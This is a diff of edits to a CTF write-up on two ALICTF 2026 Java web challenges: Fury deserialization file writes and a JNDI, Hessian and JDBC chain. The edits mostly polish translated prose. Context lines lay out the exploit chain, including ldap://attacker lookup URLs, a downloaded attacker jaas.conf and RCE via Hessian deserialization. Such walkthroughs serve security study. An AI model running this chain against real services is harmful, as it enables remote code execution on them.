@@ -10,13 +10,13 @@ tocOpen: true
 machineTranslated: true
 ---
 
-This article records two web challenges of ALICTF 2026: Fileury constructs file writing through Apache Fury deserialization, and MHGA revolves around the combined utilization of JNDI, Hessian and JDBC.
+This article records two web challenges of ALICTF 2026: Fileury constructs file writing through Apache Fury deserialization, and MHGA revolves around the an exploit chain involving JNDI, Hessian, and JDBC.
 
 ## Fileury
 
 I have been quiet for a long time since the battle of RCTF, and I was beaten to a loss in 0CTF. I never thought that Alibaba Cloud CTF would allow me to find a place to use it now.
 
-Without further ado, let’s just look at the question. The challenge uses Apache Fury for deserialization. The configuration is as follows:
+Let’s start with the challenge. The challenge uses Apache Fury for deserialization. The configuration is as follows:
 
 ```java
 Fury fury = Fury.builder()
@@ -174,7 +174,7 @@ public class ExpAspectJ {
 }
 ```
 
-Utilize the chain to trigger the process:
+Trigger the chain:
 
 ```text
 PriorityQueue.readObject()
@@ -198,7 +198,7 @@ After having the ability to write files, I tried scheduled tasks, `LD_PRELOAD`, 
 
 ![Fileury writeup screenshot 4](5.png)
 
-As the saying goes, there is no way out despite the mountains and rivers, and there is another village with dark flowers and bright flowers. In desperation, I suddenly recalled an article about FastJson write bypass. The trick is to enable the `-verbose:class` parameter and monitor the class loading status to accurately locate the unloaded JAR package for overwriting and utilization.
+At this point I remembered a Fastjson file-write bypass: enable `-verbose:class` and monitor class loading to find a JAR that has not yet been loaded, then overwrite it.
 
 By monitoring the class loading situation, `dnsns.jar` is not loaded!
 
@@ -273,7 +273,7 @@ After the game, I tried to explain to her what Apache Fury's blacklist bypass wa
 
 At that moment I understood
 
-** It’s a pity that she doesn’t understand JAVA, nor does she understand my ⚡Super! ⚡ level! ⚡Inflammation! 🔥Dance! 🔥Explosion! ⚡Explosion! ⚡Back! ⚡**
+**Alas, she understands neither Java nor my spectacular finishing move! ⚡🔥⚡**
 
 ![Fileury writeup screenshot 7](8.png)
 
@@ -289,9 +289,9 @@ At that moment I understood
 
 I once swore that I would never shed tears for Java again in my life, but MHGA's JNDI + Hessian + JDBC combination hole still made me cry. 😭
 
-### entry point {#entry point}
+### Entry point {#entry-point}
 
-The question provides a Spring Boot application. The core is that `Web.java` provides an HTTP interface, which accepts a `X-Lookup-URL` header and performs JNDI `lookup` on it.
+The challenge provides a Spring Boot application. Its `Web.java` endpoint takes an `X-Lookup-URL` header and performs a JNDI `lookup` on its value.
 
 ```java
 // Web.java
@@ -301,11 +301,11 @@ new InitialContext().lookup(url);
 
 This is a typical JNDI injection entry, and the JDK version is OpenJDK 11.0.29.
 
-### Stage 1: Construct Hessian chain {#stage-1--hessian-chain construction}
+### Stage 1: Construct the Hessian chain {#stage-1-hessian-chain}
 
-The title of the question suggests Hessian. Checking the dependencies found that `com.caucho.hessian.client.HessianProxyFactory` implements `javax.naming.spi.ObjectFactory`.
+The challenge title hints at Hessian. The dependencies show that `com.caucho.hessian.client.HessianProxyFactory` implements `javax.naming.spi.ObjectFactory`.
 
-A `Reference` pointing to `HessianProxyFactory` can be returned through JNDI, and all `Reference` attributes will be converted into the configuration of the Hessian agent.
+A `Reference` pointing to `HessianProxyFactory` can be returned through JNDI, and all `Reference` attributes will be converted into the configuration of the Hessian proxy.
 
 When JNDI performs `getObjectInstance`, a Hessian proxy object is returned. If a subsequent method is called on this proxy object, the Hessian deserialization request will be triggered.
 
@@ -334,7 +334,7 @@ public Object getObjectInstance(Object obj, Name name, Context nameCtx, Hashtabl
 }
 ```
 
-** utilization point **:
+**Exploit:**
 
 An attacker could return a crafted `Reference` via JNDI:
 
@@ -449,7 +449,7 @@ public class ExploitGenerator {
 
 Returning the Hessian proxy object directly through JNDI will not trigger RCE immediately, because `InitialContext.lookup` only returns the object and does not necessarily call any of its methods.
 
-### Stage 2: From ViburDBCPObjectFactory to Databricks JDBC {#stage-2--viburdbcpobjectfactory to-databricks-jdbc}
+### Stage 2: From ViburDBCPObjectFactory to Databricks JDBC {#stage-2-vibur-to-databricks}
 
 First of all, I think of `LookupRef` mentioned by Master Qianlan in "Exploring the Exploitation Method of JNDI Vulnerability under High Version JDK". It can trigger a second JNDI request, and subsequent calls to `getClass()` trigger Hessian deserialization, but it only exists in the Tomcat dependency.
 
@@ -581,21 +581,21 @@ Client {
 
 When the JDBC driver loads this configuration and performs authentication, `JndiLoginModule` will read `user.provider.url` and execute `ctx.lookup()`, and the entire attack chain will be closed.
 
-** attack link: **
+**Exploit chain:**
 
 1. **Attacker**: Send `X-Lookup-URL: ldap://attacker/Vibur/Exploit`
 2. **Server**: JNDI lookup -> `ViburDBCPObjectFactory`
 3. **Vibur**: Create DataSource -> Connect JDBC URL
 4. **JDBC**: Download `http://attacker/jaas.conf` -> Load `JndiLoginModule`
 5. **JAAS**: JndiLoginModule lookup `ldap://attacker/Hessian/Exploit`
-6. **Hessian**: Return `HessianProxy` (Agent `DirContext`)
+6. **Hessian**: Return `HessianProxy` (a `DirContext` proxy)
 7. **JAAS**: Call `proxy.search()` -> trigger Hessian request
 8. **Server**: Deserialize Hessian Payload -> `UnixPrintService` -> RCE
 9. **RCE**: `chmod 444 /flag && cat /flag` -> CAT FLAG
 
 ![MHGA writeup screenshot 3](11.png)
 
-### Stage 3: Get FLAG {#stage-3--get flag}
+### Stage 3: Get the flag {#stage-3-get-flag}
 
 Modify the `JNDIMap` project of master x1r0z. For specific changes, please refer to [JNDIMap 分支](https://github.com/N1etzsche0/JNDIMap).
 
